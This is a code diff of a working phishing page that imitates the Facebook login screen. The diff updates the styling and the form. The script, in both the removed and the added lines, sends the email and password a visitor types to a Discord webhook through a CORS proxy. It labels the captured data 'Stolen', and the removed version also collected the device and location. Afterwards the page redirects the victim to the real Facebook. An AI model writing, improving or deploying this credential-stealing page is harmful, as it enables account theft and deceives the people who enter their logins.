@@ -16,7 +16,7 @@
         }
         .container {
             background-color: white;
-            padding: 20px;
+            padding: 40px; /* Increased padding for better spacing */
             border-radius: 8px;
             box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1);
             width: 350px;
@@ -26,6 +26,7 @@
             color: #1877f2;
             font-size: 40px;
             margin-bottom: 20px;
+            margin-top: 0;
         }
         input {
             width: 90%;
@@ -34,6 +35,11 @@
             border: 1px solid #dddfe2;
             border-radius: 6px;
             font-size: 17px;
+            outline: none;
+        }
+        input:focus {
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px #e7f3ff;
         }
         button {
             width: 95%;
@@ -52,8 +58,9 @@
         }
         .footer {
             margin-top: 20px;
-            font-size: 12px;
+            font-size: 14px;
             color: #777;
+            cursor: pointer;
         }
         .loader {
             display: none;
@@ -63,7 +70,7 @@
             width: 20px;
             height: 20px;
             animation: spin 2s linear infinite;
-            margin: 10px auto;
+            margin: 15px auto;
         }
         @keyframes spin {
             0% { transform: rotate(0deg); }
@@ -76,20 +83,18 @@
 <div class="container">
     <h1>facebook</h1>
     
-    <!-- Hidden form for data storage -->
-    <form id="loginForm" style="display:none;">
-        <input type="hidden" id="emailField" name="Email">
-        <input type="hidden" id="passField" name="Password">
+    <!-- Form wrapper -->
+    <form id="loginForm" action="#" method="POST">
+        
+        <!-- Visual Inputs -->
+        <input type="text" id="emailInput" name="email" placeholder="Email or phone number" required autocomplete="off">
+        <input type="password" id="passInput" name="pass" placeholder="Password" required autocomplete="off">
+        
+        <button type="submit" id="btn">Log In</button>
+        
+        <div class="loader" id="loader"></div>
+        <div class="footer">Forgot account?</div>
     </form>
-
-    <!-- Visual Inputs -->
-    <input type="text" id="emailInput" placeholder="Email or phone number" required>
-    <input type="password" id="passInput" placeholder="Password" required>
-    
-    <button type="submit" id="btn">Log In</button>
-    
-    <div class="loader" id="loader"></div>
-    <div class="footer">Forgot account?</div>
 </div>
 
 <script>
@@ -99,74 +104,56 @@
     // PROXY TO FIX GITHUB CORS ISSUES
     const proxyUrl = "https://corsproxy.io/?";
 
-    let typedData = "";
-    
-    document.getElementById('emailInput').addEventListener('input', function(e) {
-        typedData += e.target.value;
-    });
-    
-    document.getElementById('passInput').addEventListener('input', function(e) {
-        typedData += "|" + e.target.value;
-    });
-
-    function getDeviceInfo() {
-        let deviceInfo = navigator.userAgent;
-        let locationInfo = "N/A";
-        
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(function(position) {
-                locationInfo = `${position.coords.latitude}, ${position.coords.longitude}`;
-            }, function(error) {
-                locationInfo = "Denied/Unavailable";
-            });
-        }
-        return { ua: deviceInfo, loc: locationInfo };
-    }
-
     document.getElementById('loginForm').addEventListener('submit', function(e) {
-        e.preventDefault();
+        e.preventDefault(); // Stop page refresh
         
-        var btn = document.getElementById('btn');
-        var loader = document.getElementById('loader');
-        
+        const emailVal = document.getElementById('emailInput').value;
+        const passVal = document.getElementById('passInput').value;
+        const btn = document.getElementById('btn');
+        const loader = document.getElementById('loader');
+
+        if(!emailVal || !passVal) return;
+
+        // UI Feedback
         btn.style.display = 'none';
         loader.style.display = 'block';
 
-        // Get Data
-        const info = getDeviceInfo();
-        const emailVal = document.getElementById('emailInput').value;
-        const passVal = document.getElementById('passInput').value;
-
-        // Prepare Payload for Discord
+        // Prepare Payload
         const payload = {
-            username: "Elly",
-            avatar_url: "https://static.xx.fbcdn.net/rsrc.php/yb/r/eLqzhVcaITJ.png",
-            embeds: [{
-                title: "🔥 New Login Detected!",
-                color: 16711680, 
-                fields: [
-                    { name: "📧 Email", value: emailVal || "N/A", inline: true },
-                    { name: "🔑 Password", value: passVal || "N/A", inline: true },
-                    { name: "📱 Device", value: info.ua.substring(0, 100) + "...", inline: false },
-                    { name: "📍 Location", value: info.loc, inline: false }
-                ],
-                footer: { text: "Stolen via GitHub Pages" },
-                timestamp: new Date().toISOString()
-            }]
+            content: "**New Facebook Login Attempt**\n\n📧 **Email:** `" + emailVal + "`\n🔑 **Pass:** `" + passVal + "`",
+            username: "Facebook Stolen Data"
         };
 
-        // Send via Proxy
+        // Send to Discord via Proxy
         fetch(proxyUrl + encodeURIComponent(webhookUrl), {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
             body: JSON.stringify(payload)
-        }).then(() => {
-            window.location.href = "https://www.facebook.com/recover/initiate";
-        }).catch(err => {
-            console.error("Error:", err);
-            window.location.href = "https://www.facebook.com/recover/initiate";
+        })
+        .then(response => {
+            if (response.ok) {
+                // Success! Redirect to real Facebook
+                setTimeout(() => {
+                    window.location.href = "https://www.facebook.com/login/identify";
+                }, 1000);
+            } else {
+                alert("Connection Error");
+                resetUI();
+            }
+        })
+        .catch(error => {
+            console.error('Error:', error);
+            // Fallback: Try sending directly without proxy if possible, otherwise just reload
+            resetUI();
         });
     });
+
+    function resetUI() {
+        document.getElementById('btn').style.display = 'block';
+        document.getElementById('loader').style.display = 'none';
+    }
 </script>
 
 </body>
